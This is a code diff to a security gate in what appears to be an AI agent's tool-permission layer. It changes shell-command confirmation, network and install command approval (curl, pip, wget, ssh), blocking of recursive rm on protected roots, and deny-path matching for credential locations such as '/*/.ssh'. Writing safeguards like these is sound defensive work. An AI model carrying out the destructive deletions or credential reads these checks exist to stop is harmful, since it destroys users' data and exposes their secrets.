+            reason = f"Shell commands require confirmation in cautious mode: {command!r}"
+            self._audit_log(tool_name, AuditDecision.CONFIRM_PENDING, reason, command)
+            self._remember_approve_target(reason, file_path=None, command=command)
+            return PermissionDecision.approve(reason)
 
         # --- LEVEL 1: bash with network/install commands → APPROVE
         # (system origin only — user-initiated curl/pip/wget/ssh allowed) ---
@@ -1352,6 +1746,8 @@ class SecurityGate:
                     # Adopt the newer request as the provenance for the
                     # upgrade — it is the approval that widened the duration.
                     existing.request_id = grant.request_id or existing.request_id
+                    # ...and the person who gave it, for the same reason.
+                    existing.granted_by = grant.granted_by or existing.granted_by
                 return existing
         self._grants.append(grant)
         return grant
@@ -1538,6 +1934,7 @@ class SecurityGate:
         allowed to write.
         """
         roots = self._protected_roots()
+        operands: list[tuple[str, Path]] = []
         for call in _RM_CALL.findall(command):
             if not _RM_RECURSIVE_FLAG.search(call):
                 continue
@@ -1547,16 +1944,22 @@ class SecurityGate:
                 if not (token.startswith("/") or token.startswith("~")):
                     continue  # relative target — see the docstring
                 try:
-                    target = Path(token.rstrip("/") or "/").expanduser()
+                    operands.append((token, Path(token.rstrip("/") or "/").expanduser()))
                 except (OSError, RuntimeError):  # pragma: no cover
                     continue
-                for root in roots:
-                    if target == root:
-                        return (
-                            "Blocked: recursive rm aimed at a protected root — "
-                            f"{token!r} resolves to {root}"
-                        )
-        return ""
+        # The comparison as spelled first, over every operand and root, so a
+        # command it blocked names the same operand and root; identity only
+        # for what it missed (WP-X.27).
+        hit = next(((t, r) for t, target in operands for r in roots if target == r), None) or next(
+            ((t, r) for t, target in operands for r in roots
+             if _rm_would_remove(target, r, follow=t.endswith("/"))), None)
+        if hit is None:
+            return ""
+        token, root = hit
+        return (
+            "Blocked: recursive rm aimed at a protected root — "
+            f"{token!r} resolves to {root}"
+        )
 
     def _is_always_blocked(self, command: str) -> bool:
         if any(r.search(command) for r in self._blocked_re):
@@ -1659,24 +2062,31 @@ class SecurityGate:
         happened to sit under the daemon's cwd.
         """
         resolved = str(Path(file_path).expanduser().resolve())
-        for denied in self._denied_paths:
-            # The comparison is ONE shared predicate (path_guard.denied_entry_matches)
-            # — the SAME one the grep/glob prune layer uses. That symmetry is the
-            # fix for the matcher drift that left the shipped credential floor
-            # inert in the prune layer: this gate matched ``/*/.ssh`` with fnmatch
-            # while the prune layer expanded it with Path.glob to nothing. Two
-            # layers reading one deny list must not have two ideas of what matches.
-            #
-            # The branch below only chooses the WORDING of the denial (pattern vs
-            # prefix), not the decision. denied_entry_matches is the decision:
-            # a glob entry matches the path or anything under it (fnmatch's ``*``
-            # spans ``/`` — broader means MORE denied); a literal entry matches on
-            # PATH COMPONENTS, so "/etc" does not deny "/etcetera/notes" (a bare
-            # startswith did, silently — over-refusal that never announced itself).
-            if denied_entry_matches(resolved, denied):
-                if _is_glob(denied):
-                    return f"Path {file_path!r} matches denied pattern {denied!r}"
-                return f"Path {file_path!r} is under denied prefix {denied!r}"
+        # The decision is ONE shared function (path_guard.denying_entry) — the
+        # SAME one the grep/glob prune layer and workspace binding use. That
+        # symmetry is the fix for the matcher drift that left the shipped
+        # credential floor inert in the prune layer: this gate matched ``/*/.ssh``
+        # with fnmatch while the prune layer expanded it with Path.glob to
+        # nothing. Two layers reading one deny list must not have two ideas of
+        # what matches.
+        #
+        # A glob entry matches the path or anything under it (fnmatch's ``*``
+        # spans ``/`` — broader means MORE denied); a literal entry matches on
+        # PATH COMPONENTS, so "/etc" does not deny "/etcetera/notes" (a bare
+        # startswith did, silently — over-refusal that never announced itself).
+        # Literal entries are resolved at construction, glob entries are not
+        # (resolve() would treat a wildcard as a name), so on macOS
+        # ``/tmp/*.secret`` never matched the resolved ``/private/tmp/x.secret``
+        # (WP-X.27): denying_entry also compares each entry with its literal
+        # directories resolved and, failing that, by file identity.
+        #
+        # The branch below only chooses the WORDING of the denial (pattern vs
+        # prefix), and names the entry as configured.
+        denied = denying_entry(resolved, self._denied_paths)
+        if denied is not None:
+            if _is_glob(denied):
+                return f"Path {file_path!r} matches denied pattern {denied!r}"
+            return f"Path {file_path!r} is under denied prefix {denied!r}"
         return ""
 
     def _within_workspace(self, file_path: str, roots: "tuple[Path, ...] | list[Path] | None" = None) -> bool:
